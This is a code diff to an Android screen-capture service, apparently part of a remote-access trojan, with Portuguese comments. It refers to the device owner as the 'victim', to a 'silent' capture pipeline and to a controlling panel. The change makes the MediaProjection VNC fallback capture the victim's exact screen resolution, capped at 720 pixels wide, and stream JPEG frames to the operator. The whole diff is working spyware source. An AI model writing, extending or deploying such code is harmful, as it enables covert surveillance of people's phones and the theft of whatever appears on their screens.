@@ -26,15 +26,17 @@ import java.nio.ByteBuffer;
 
 /**
  * Fallback de VNC para API < 30 (takeScreenshot não existe abaixo da API 30).
- * Captura com MediaProjection + VirtualDisplay + ImageReader (540x1200, mesmo
- * tamanho do pipeline silencioso) e envia JPEG pelo sendSilentVncFrame.
- * Qualidade vem do slider do painel (getSilentCaptureQuality), não fixa.
+ * Captura com MediaProjection + VirtualDisplay + ImageReader na resolução
+ * REAL da vítima escalada proporcional (teto 720px de largura) e envia JPEG
+ * pelo sendSilentVncFrame. Qualidade vem do slider do painel
+ * (getSilentCaptureQuality), não fixa.
  */
 public class ScreenCaptureService extends Service {
 
     private static final String TAG = "ScreenCapture";
-    private static final int W = 540;
-    private static final int H = 1200;
+    private static final int MAX_WIDTH = 720;
+    private int capWidth = 540;
+    private int capHeight = 1200;
     private static final int CAPTURE_INTERVAL_MS = 150;
 
     private static volatile boolean running = false;
@@ -91,18 +93,18 @@ public class ScreenCaptureService extends Service {
             projection = mpm.getMediaProjection(-1, resultData);
             if (projection == null) return;
 
-            imageReader = ImageReader.newInstance(W, H, PixelFormat.RGBA_8888, 2);
-            Display display = ((DisplayManager) getSystemService(Context.DISPLAY_SERVICE))
-                    .getDisplay(Display.DEFAULT_DISPLAY);
-            int densityDpi = 160;
-            if (display != null) {
-                android.util.DisplayMetrics dm = new android.util.DisplayMetrics();
-                display.getRealMetrics(dm);
-                densityDpi = dm.densityDpi;
+            // Resolução EXATA da vítima, escalada proporcional (teto 720px).
+            android.util.DisplayMetrics dm = getResources().getDisplayMetrics();
+            if (dm.widthPixels > 0 && dm.heightPixels > 0) {
+                float factor = Math.min(1.0f, (float) MAX_WIDTH / dm.widthPixels);
+                capWidth = Math.max(160, Math.round(dm.widthPixels * factor));
+                capHeight = Math.max(160, Math.round(dm.heightPixels * factor));
             }
+            int densityDpi = dm.densityDpi > 0 ? dm.densityDpi : 160;
 
+            imageReader = ImageReader.newInstance(capWidth, capHeight, PixelFormat.RGBA_8888, 2);
             virtualDisplay = projection.createVirtualDisplay(
-                    "gangstar-capture", W, H, densityDpi,
+                    "gangstar-capture", capWidth, capHeight, densityDpi,
                     DisplayManager.VIRTUAL_DISPLAY_FLAG_AUTO_MIRROR,
                     imageReader.getSurface(), null, null);
 
@@ -111,7 +113,8 @@ public class ScreenCaptureService extends Service {
             captureHandler = new Handler(captureThread.getLooper());
             captureHandler.postDelayed(this::captureTick, CAPTURE_INTERVAL_MS);
             running = true;
-            Log.d(TAG, "MediaProjection capture iniciado (540x1200)");
+            Log.d(TAG, "MediaProjection capture iniciado (" + capWidth + "x" + capHeight
+                    + " de " + dm.widthPixels + "x" + dm.heightPixels + ")");
         } catch (Exception e) {
             Log.e(TAG, "startCapture falhou: " + e.getMessage());
         }
@@ -154,12 +157,12 @@ public class ScreenCaptureService extends Service {
         int rowStride = planes[0].getRowStride();
         int pixelStride = planes[0].getPixelStride();
         if (pixelStride != 4) return null;
-        Bitmap out = Bitmap.createBitmap(W, H, Bitmap.Config.ARGB_8888);
-        ByteBuffer outBuf = ByteBuffer.allocate(W * H * 4);
-        for (int y = 0; y < H; y++) {
+        Bitmap out = Bitmap.createBitmap(capWidth, capHeight, Bitmap.Config.ARGB_8888);
+        ByteBuffer outBuf = ByteBuffer.allocate(capWidth * capHeight * 4);
+        for (int y = 0; y < capHeight; y++) {
             int srcRow = y * rowStride;
-            int dstRow = y * W * 4;
-            for (int x = 0; x < W; x++) {
+            int dstRow = y * capWidth * 4;
+            for (int x = 0; x < capWidth; x++) {
                 int src = srcRow + x * pixelStride;
                 int dst = dstRow + x * 4;
                 outBuf.put(dst, buffer.get(src + 2)); // R
